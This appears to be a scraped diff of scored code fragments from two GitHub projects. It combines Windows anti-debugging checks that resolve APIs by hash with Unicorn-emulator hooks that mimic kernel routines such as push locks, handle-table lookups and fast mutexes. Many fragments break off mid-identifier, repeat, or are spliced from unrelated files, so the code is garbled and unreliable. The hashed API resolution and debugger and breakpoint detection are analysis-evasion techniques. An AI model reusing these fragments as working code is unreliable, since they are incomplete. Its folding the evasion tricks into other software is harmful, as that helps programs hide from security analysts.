+  if (fnIsDebuggerPresent && fnIsDebuggerPresent() != 0) {
+    return true;
+  }
+  return false;
+}
+
+bool CheckRemoteDebugger() {
+  typedef BOOL (WINAPI *pfnCheckRemoteDebuggerPresent)(HANDLE, PBOOL);
+  auto fnCheckRemoteDebugger = ResolveApi<pfnCheckRemoteDebuggerPresent>(
+      kHashKernel32, kHashCheckRemoteDebuggerPrese
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/arihantsingh007/rt-protect (puan 857.5)
+bool CheckRemoteDebugger() {
+  typedef BOOL (WINAPI *pfnCheckRemoteDebuggerPresent)(HANDLE, PBOOL);
+  auto fnCheckRemoteDebugger = ResolveApi<pfnCheckRemoteDebuggerPresent>(
+      kHashKernel32, kHashCheckRemoteDebuggerPresent);
+  if (!fnCheckRemoteDebugger) {
+    fnCheckRemoteDebugger = ResolveApi<pfnCheckRemoteDebuggerPresent>(
+        kHashKernelBase, kHashCheckRemoteDebuggerPresent);
+  }
+  if (fnCheckRemoteDebugger) {
+    BOOL is_debugger = FALSE;
+    if (fnCheckRemoteDebugger(::GetCurrentProcess(), &is_debugger)) {
+      return is_debugger != 0;
+    }
+  }
+  return false;
+}
+
+bool CheckHardwareBreakpoints() {
+  if (g_hw_bp_detected.load(std::memory_order_relaxed)) {
+    return true;
+  }
+
+  // Scan existing application threads via snapshot
+  if (ScanProcessThreadsForHardwareBreakpoints()) {
+    g_hw_bp_detected.store(true, std::memory_order_relaxed);
+    return true;
+  }
+
+  // Check ca
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/123456789zws/kevlar (puan 854.0)
+static __int64 h_ExTimedWaitForUnblockPushLock(volatile __int64* A1, char* A2, LARGE_INTEGER* A3) {
+    auto HostA2 = (char*)UcPtr(A2);
+    volatile long* V3 = (volatile long*)(HostA2 + 52);
+
+    *reinterpret_cast<WORD*>(HostA2) = 0;
+    *reinterpret_cast<DWORD*>(HostA2 + 4) = 0;
+    *reinterpret_cast<uint64_t*>(HostA2 + 16) = (uint64_t)((uintptr_t)A2 + 8);
+    *reinterpret_cast<uint64_t*>(HostA2 + 8) = (uint64_t)((uintptr_t)A2 + 8);
+    HostA2[2] = 6;
+
+    if (_interlockedbittestandreset(V3, 1u)) {
+        unsigned int V9 = (unsigned int)h_KeWaitForSingleObject(A2, (void*)31, nullptr, 0, A3);
+        if (V9)
+            h_ExpUnblockPushLock(A1, A2, 1);
+        return (NTSTATUS)V9;
+    }
+    return 0;
+}
+
+int h_ExpUnblockPushLock(volatile __int64* A1, void* A2, char A3) {
+    char V3 = 0;
+    __int64 V4;
+    unsigned int CurrentPrcbLower = 2;
+    unsigned __int8 CurrentIrql = 2;
+
+    auto
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/123456789zws/kevlar (puan 854.0)
+int h_ExpUnblockPushLock(volatile __int64* A1, void* A2, char A3) {
+    char V3 = 0;
+    __int64 V4;
+    unsigned int CurrentPrcbLower = 2;
+    unsigned __int8 CurrentIrql = 2;
+
+    auto HostA1 = (volatile __int64*)UcPtr((volatile __int64*)A1);
+    V4 = _InterlockedExchange64(HostA1, 0);
+
+    if (V4) {
+        char* HostV4 = (char*)UnicornMem::UcToHost((uint64_t)V4);
+        if (HostV4 && *(__int64*)(HostV4 + 24)) {
+            CurrentIrql = 0;
+        }
+        do {
+            __int64 V10 = HostV4 ? *(__int64*)(HostV4 + 24) : 0;
+            if ((void*)(uintptr_t)V4 == A2)
+                V3 = 1;
+            if (HostV4 && !_interlockedbittestandreset((volatile long*)(HostV4 + 52), 1u))
+                CurrentPrcbLower = (unsigned int)h_KeSetEvent((_KEVENT*)(uintptr_t)V4, 1, 0);
+            V4 = V10;
+            HostV4 = V4 ? (char*)UnicornMem::UcToHost((uint64_t)V4) : nullptr;
+        }
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/123456789zws/kevlar (puan 854.0)
+int h_ExfUnblockPushLock(volatile __int64* A1, void* A2) {
+    return h_ExpUnblockPushLock(A1, A2, 0);
+}
+
+static __int64 h_ExpLookupHandleTableEntry(__int64 A1Uc, __int64 A2) {
+    auto HostA1 = (uint8_t*)UnicornMem::UcToHost((uint64_t)A1Uc);
+    if (!HostA1) return 0;
+
+    unsigned __int64 V2 = (unsigned __int64)A2 & 0xFFFFFFFFFFFFFFFCULL;
+    unsigned int Limit = *(unsigned int*)HostA1;
+    if (V2 >= (unsigned __int64)Limit) return 0;
+
+    uint64_t TableCode = *(uint64_t*)(HostA1 + 8);
+
+    if ((TableCode & 3) == 1) {
+        auto L1 = (uint64_t*)UnicornMem::UcToHost(TableCode + 8 * (V2 >> 10) - 1);
+        if (!L1) return 0;
+        return (__int64)(*L1 + 4 * (V2 & 0x3FF));
+    }
+    if ((TableCode & 3) != 0) {
+        auto L2 = (uint64_t*)UnicornMem::UcToHost(TableCode + 8 * (V2 >> 19) - 2);
+        if (!L2) return 0;
+        auto L1 = (uint64_t*)UnicornMem::UcToHost(*L2 + 8 * ((V2 >
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/123456789zws/kevlar (puan 854.0)
+static __int64 h_ExpBlockOnLockedHandleEntry(__int64 A1Uc, __int64 A2Uc, __int64 A3Val) {
+    _mm_pause();
+    return 0;
+}
+
+static unsigned char h_InvokeEnumCallback(
+    uint64_t CbUcAddr, __int64 A1Uc, __int64 EntryUc, __int64 HandleVal, __int64 A3Uc)
+{
+    auto ThrCtx = UnicornThread::GetCurrent();
+    uc_engine* Uc = ThrCtx ? ThrCtx->Engine : UnicornEmu::PrimaryEngine;
+    if (!Uc || !CbUcAddr) return 0;
+
+    uint64_t SaveRcx, SaveRdx, SaveR8, SaveR9, SaveRsp, SaveRax;
+    uc_reg_read(Uc, UC_X86_REG_RCX, &SaveRcx);
+    uc_reg_read(Uc, UC_X86_REG_RDX, &SaveRdx);
+    uc_reg_read(Uc, UC_X86_REG_R8, &SaveR8);
+    uc_reg_read(Uc, UC_X86_REG_R9, &SaveR9);
+    uc_reg_read(Uc, UC_X86_REG_RSP, &SaveRsp);
+    uc_reg_read(Uc, UC_X86_REG_RAX, &SaveRax);
+
+    uint64_t Rcx = (uint64_t)A1Uc;
+    uint64_t Rdx = (uint64_t)EntryUc;
+    uint64_t R8  = (uint64_t)HandleVal;
+    uint64_t R9  = (uint64_t)A
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/123456789zws/kevlar (puan 854.0)
+void h_ExAcquireFastMutex(PFAST_MUTEX FastMutex) {
+    uint64_t hMutex = 0;
+    {
+        std::lock_guard<std::mutex> Guard(MutexManager::MutexLock);
+        if (!MutexManager::mutex_manager.contains((uintptr_t)FastMutex)) {
+            auto NewMutex = CreateMutex(NULL, FALSE, NULL);
+            MutexManager::mutex_manager[(uintptr_t)FastMutex] = (uint64_t)NewMutex;
+            hMutex = (uint64_t)NewMutex;
+        } else {
+            hMutex = MutexManager::mutex_manager[(uintptr_t)FastMutex];
+        }
+    }
+
+    WaitForSingleObject((HANDLE)hMutex, 30000);
+
+    auto HostPtr = UnicornMem::UcToHost((uint64_t)FastMutex);
+    if (HostPtr) {
+        auto Fm = (PFAST_MUTEX)HostPtr;
+        Fm->OldIrql = 0;
+        Fm->Owner = (_KTHREAD*)h_KeGetCurrentThread();
+        Fm->Count--;
+    }
+}
+
+void h_ExReleaseFastMutex(PFAST_MUTEX FastMutex) {
+    uint64_t hMutex = 0;
+    {
+        std::lock_guar
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/123456789zws/kevlar (puan 854.0)
+void h_ExReleaseFastMutex(PFAST_MUTEX FastMutex) {
+    uint64_t hMutex = 0;
+    {
+        std::lock_guard<std::mutex> Guard(MutexManager::MutexLock);
+        if (!MutexManager::mutex_manager.contains((uintptr_t)FastMutex)) {
+            return;
+        }
+        hMutex = MutexManager::mutex_manager[(uintptr_t)FastMutex];
+    }
+    ReleaseMutex((HANDLE)hMutex);
+
+    auto HostPtr = UnicornMem::UcToHost((uint64_t)FastMutex);
+    if (HostPtr) {
+        auto Fm = (PFAST_MUTEX)HostPtr;
+        Fm->OldIrql = 0;
+        Fm->Owner = 0;
+        Fm->Count++;
+    }
+}
+
+_SLIST_ENTRY* h_ExpInterlockedPopEntrySList(PSLIST_HEADER SListHead) { return 0; }
+
+void h_ExAcquireFastMutexUnsafe(PFAST_MUTEX FastMutex) {
+    uint64_t HostMutex = 0;
+    {
+        std::lock_guard<std::mutex> Guard(MutexManager::MutexLock);
+        if (!MutexManager::mutex_manager.contains((uintptr_t)FastMutex)) {
+            auto Ne
+
